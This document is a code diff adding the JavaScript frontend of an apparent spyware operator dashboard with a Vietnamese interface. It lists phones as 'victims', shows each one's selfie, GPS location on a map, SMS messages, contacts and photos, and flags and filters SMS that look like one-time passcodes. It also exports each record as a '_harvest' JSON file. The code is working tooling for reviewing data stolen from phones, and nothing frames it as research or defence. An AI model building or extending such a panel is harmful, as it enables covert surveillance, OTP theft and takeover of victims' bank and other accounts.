+      }
+      const blob = new Blob([JSON.stringify(current, null, 2)], { type: 'application/json' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = `${(current.deviceModel || 'device').replace(/\s+/g, '_')}_harvest.json`;
+      a.click();
+      URL.revokeObjectURL(url);
+    }
+
+    function hasOtp(r) {
+      return (r.sms || []).some(m => m.looksLikeOtp || /otp|mã|code|xác thực|xác minh/i.test(m.body || ''));
+    }
+
+    function setDeviceFilter(filter, el) {
+      deviceFilter = filter;
+      document.querySelectorAll('.filter-row .pill-btn').forEach(p => p.classList.remove('active'));
+      if (el) el.classList.add('active');
+      renderDeviceSidebar();
+    }
+
+    function setSectionTab(tab, el) {
+      sectionTab = tab;
+      document.querySelectorAll('.segmented .seg-btn').forEach(t => t.classList.remove('active'));
+      if (el) el.classList.add('active');
+      document.querySelectorAll('#victimDetails .panel').forEach(card => {
+        const group = card.getAttribute('data-group');
+        card.style.display = (tab === 'all' || group === tab) ? 'flex' : 'none';
+      });
+      if ((tab === 'all' || tab === 'intel') && map) {
+        setTimeout(() => map.invalidateSize(), 100);
+      }
+    }
+
+    function updateDashboard() {
+      const totalVictims = records.length;
+      document.getElementById('totalVictimsCount').innerText = totalVictims;
+      document.getElementById('sidebarDeviceCount').innerText = totalVictims;
+
+      let totalLocations = 0;
+      let totalSms = 0;
+      let totalContacts = 0;
+
+      records.forEach(r => {
+        if (r.location && r.location.lat) totalLocations++;
+        totalSms += (r.sms ? r.sms.length : 0);
+        totalContacts += (r.contacts ? r.contacts.length : 0);
+      });
+
+      document.getElementById('totalLocationsCount').innerText = totalLocations;
+      document.getElementById('totalSmsCount').innerText = totalSms;
+      document.getElementById('totalContactsCount').innerText = totalContacts;
+
+      const emptyState = document.getElementById('emptyState');
+      const victimWorkspace = document.getElementById('victimWorkspace');
+
+      if (totalVictims === 0) {
+        emptyState.style.display = 'flex';
+        victimWorkspace.style.display = 'none';
+        document.getElementById('targetTabs').innerHTML = '';
+        return;
+      }
+
+      emptyState.style.display = 'none';
+      victimWorkspace.style.display = 'flex';
+
+      renderDeviceSidebar();
+      renderSelectedVictim();
+    }
+
+    function renderDeviceSidebar() {
+      const targetTabs = document.getElementById('targetTabs');
+      const query = (document.getElementById('deviceSearchInput').value || '').toLowerCase().trim();
+
+      const filtered = records
+        .map((r, idx) => ({ r, idx }))
+        .filter(({ r }) => {
+          if (deviceFilter === 'otp' && !hasOtp(r)) return false;
+          if (deviceFilter === 'gps' && !(r.location && r.location.lat)) return false;
+          if (deviceFilter === 'selfie' && !r.selfie) return false;
+          if (query) {
+            const name = (r.deviceModel || 'Android Target').toLowerCase();
+            const time = new Date(r.receivedAt).toLocaleTimeString('vi-VN').toLowerCase();
+            return name.includes(query) || time.includes(query);
+          }
+          return true;
+        });
+
+      if (filtered.length === 0) {
+        targetTabs.innerHTML = '<div style="color: var(--text-muted); font-size: 12.5px; text-align: center; padding: 24px 10px;">Không tìm thấy thiết bị phù hợp.</div>';
+        return;
+      }
+
+      targetTabs.innerHTML = filtered.map(({ r, idx }) => {
+        const time = new Date(r.receivedAt).toLocaleTimeString('vi-VN');
+        const active = idx === selectedRecordIndex ? 'active' : '';
+        const smsCount = r.sms ? r.sms.length : 0;
+        const contactsCount = r.contacts ? r.contacts.length : 0;
+        const photosCount = r.photoCount || (r.recentPhotos ? r.recentPhotos.length : 0);
+        const otpFlag = hasOtp(r);
+
+        return `
+          <div class="device-card ${active}" onclick="selectRecord(${idx})">
+            <div class="device-card-top">
+              <div class="device-model">
+                <i class="fa-solid fa-mobile-screen" style="color: ${active ? 'var(--primary)' : 'var(--text-muted)'};"></i>
+                <span>${escapeHtml(r.deviceModel || 'Android Target')}</span>
+              </div>
+              <span class="device-time mono">${time}</span>
+            </div>
+            <div class="device-chips">
+              ${r.selfie ? '<span class="chip selfie"><i class="fa-solid fa-camera"></i> Selfie</span>' : ''}
+              ${r.location && r.location.lat ? '<span class="chip gps"><i class="fa-solid fa-location-dot"></i> GPS</span>' : ''}
+              ${otpFlag ? '<span class="chip otp"><i class="fa-solid fa-key"></i> OTP</span>' : ''}
+              <span class="chip"><i class="fa-solid fa-comment-sms"></i> ${smsCount}</span>
+              <span class="chip"><i class="fa-solid fa-address-book"></i> ${contactsCount}</span>
+              <span class="chip"><i class="fa-solid fa-image"></i> ${photosCount}</span>
+            </div>
+          </div>
+        `;
+      }).join('');
+    }
+
+    function selectRecord(idx) {
+      selectedRecordIndex = idx;
+      document.getElementById('contactSearchInput').value = '';
+      renderDeviceSidebar();
+      renderSelectedVictim();
+    }
+
+    function renderSelectedVictim() {
+      const current = records[selectedRecordIndex];
+      if (!current) return;
+
+      document.getElementById('selectedDeviceTitle').innerText = current.deviceModel || 'Android Target';
+      document.getElementById('selectedDeviceSubtitle').innerText =
+        `Nhận lúc ${new Date(current.receivedAt).toLocaleString('vi-VN')}`;
+
+      // Selfie
+      const selfieImg = document.getElementById('selfieImage');
+      const selfieEmpty = document.getElementById('selfieEmpty');
+      if (current.selfie) {
+        selfieImg.src = current.selfie.startsWith('data:')
+          ? current.selfie
+          : `data:image/jpeg;base64,${current.selfie}`;
+        selfieImg.style.display = 'block';
+        selfieEmpty.style.display = 'none';
+      } else {
+        selfieImg.src = '';
+        selfieImg.style.display = 'none';
+        selfieEmpty.style.display = 'block';
+      }
+
+      // Map
+      const coordsText = document.getElementById('coordsText');
+      const googleMapsLink = document.getElementById('googleMapsLink');
+      const gpsStatusTag = document.getElementById('gpsStatusTag');
+
+      if (current.location && current.location.lat && current.location.lng) {
+        const lat = current.location.lat;
+        const lng = current.location.lng;
+        coordsText.innerText = `Toạ độ: ${lat.toFixed(5)}, ${lng.toFixed(5)}`;
+        googleMapsLink.href = `https://www.google.com/maps?q=${lat},${lng}`;
+        googleMapsLink.style.display = 'inline-flex';
+        gpsStatusTag.innerText = 'GPS LOCKED';
+        setTimeout(() => initOrUpdateMap(lat, lng), 100);
+      } else {
+        coordsText.innerText = 'Toạ độ: Không có tín hiệu hoặc chưa cấp quyền';
+        googleMapsLink.style.display = 'none';
+        gpsStatusTag.innerText = 'NO SIGNAL';
+        if (map) map.setView([21.0285, 105.8542], 5);
+      }
+
+      // SMS
+      const smsList = current.sms || [];
+      const smsContainer = document.getElementById('smsListContainer');
+      document.getElementById('smsCountBadge').innerText = `${smsList.length} SMS`;
+
+      if (smsList.length === 0) {
+        smsContainer.innerHTML = '<div style="color: var(--text-muted); font-size: 13px; text-align: center; padding: 20px;">Không có tin nhắn nào.</div>';
+      } else {
+        smsContainer.innerHTML = smsList.map(m => {
+          const isOtp = m.looksLikeOtp || /otp|mã|code|xác thực|xác minh/i.test(m.body || '');
+          const dateStr = m.date ? new Date(m.date).toLocaleString('vi-VN') : '';
+          return `
+            <div class="sms-card ${isOtp ? 'is-otp' : ''}">
+              <div class="sms-top">
+                <span class="sms-sender">${escapeHtml(m.address || 'Unknown')}</span>
+                ${isOtp ? '<span class="otp-badge">OTP</span>' : ''}
+              </div>
+              <div class="sms-body">${escapeHtml(m.body)}</div>
+              ${dateStr ? `<div class="sms-time mono">${dateStr}</div>` : ''}
+            </div>
+          `;
+        }).join('');
+      }
+
+      // Contacts
+      renderContacts(current.contacts || []);
+
+      // Photos
+      const photosContainer = document.getElementById('photosContainer');
+      document.getElementById('photosCountBadge').innerText =
+        `${current.photoCount || (current.recentPhotos ? current.recentPhotos.length : 0)} ẢNH`;
+
+      if (!current.recentPhotos || current.recentPhotos.length === 0) {
+        photosContainer.innerHTML = '<div style="color: var(--text-muted); font-size: 13px; padding: 20px; grid-column: 1/-1;">Không có ảnh thumbnail.</div>';
+      } else {
+        photosContainer.innerHTML = current.recentPhotos.map(p => {
+          const src = p.thumb ? (p.thumb.startsWith('data:') ? p.thumb : `data:image/jpeg;base64,${p.thumb}`) : '';
+          if (!src) return '';
+          return `<img class="photo-thumb" src="${src}" alt="Photo" onclick="openLightbox(this.src)" />`;
+        }).join('');
+      }
+    }
+
+    function renderContacts(contacts) {
+      const container = document.getElementById('contactsContainer');
+      document.getElementById('contactsCountBadge').innerText = `${contacts.length} LIÊN HỆ`;
+
+      if (!contacts || contacts.length === 0) {
+        container.innerHTML = '<div style="color: var(--text-muted); font-size: 13px; padding: 20px; grid-column: 1/-1;">Không có danh bạ.</div>';
+        return;
+      }
+
+      container.innerHTML = contacts.map(c => {
+        const initials = (c.name || '?').substring(0, 2).toUpperCase();
+        return `
+          <div class="contact-item">
+            <div class="avatar">${escapeHtml(initials)}</div>
+            <div style="overflow: hidden;">
+              <div class="contact-name" title="${escapeHtml(c.name)}">${escapeHtml(c.name)}</div>
+              <div class="contact-phone mono">${escapeHtml(c.phone || '(không có số)')}</div>
+            </div>
+          </div>
+        `;
+      }).join('');
+    }
+
+    function filterContacts() {
+      const query = document.getElementById('contactSearchInput').value.toLowerCase().trim();
+      const current = records[selectedRecordIndex];
+      if (!current || !current.contacts) return;
+      const filtered = current.contacts.filter(c =>
+        (c.name && c.name.toLowerCase().includes(query)) ||
+        (c.phone && c.phone.toLowerCase().includes(query))
+      );
+      renderContacts(filtered);
+    }
+
+    function initOrUpdateMap(lat, lng) {
+      const coordsKey = `${lat.toFixed(5)},${lng.toFixed(5)}`;
+      const theme = document.documentElement.getAttribute('data-theme') || 'light';
+
+      if (!map) {
+        map = L.map('map', {
+          preferCanvas: true,
+          fadeAnimation: false,
+          zoomAnimation: true,
+        }).setView([lat, lng], 15);
+        tileLayer = L.tileLayer(getMapTileUrl(theme), {
+          subdomains: 'abcd',
+          maxZoom: 19,
+          attribution: '&copy; OpenStreetMap &copy; CARTO',
+        }).addTo(map);
+        marker = L.marker([lat, lng]).addTo(map);
+        marker.bindPopup(`<b>Vị trí thiết bị</b><br>Lat: ${lat}<br>Lng: ${lng}`).openPopup();
+        lastCoordsKey = coordsKey;
+      } else {
+        map.invalidateSize(false);
+        if (lastCoordsKey !== coordsKey) {
+          map.setView([lat, lng], 15, { animate: false });
+          if (marker) {
+            marker.setLatLng([lat, lng]);
+          } else {
+            marker = L.marker([lat, lng]).addTo(map);
+          }
+          marker.bindPopup(`<b>Vị trí thiết bị</b><br>Lat: ${lat}<br>Lng: ${lng}`).openPopup();
+          lastCoordsKey = coordsKey;
+        }
+      }
+    }
+
+    function openLightbox(src) {
+      if (!src) return;
+      document.getElementById('lightboxImg').src = src;
+      document.getElementById('lightbox').classList.add('open');
+    }
+
+    function closeLightbox() {
+      document.getElementById('lightbox').classList.remove('open');
+    }
+
+    function escapeHtml(text) {
+      if (!text) return '';
+      return String(text)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;")
+        .replace(/'/g, "&#039;");
+    }
+  </script>
+</body>
+</html>
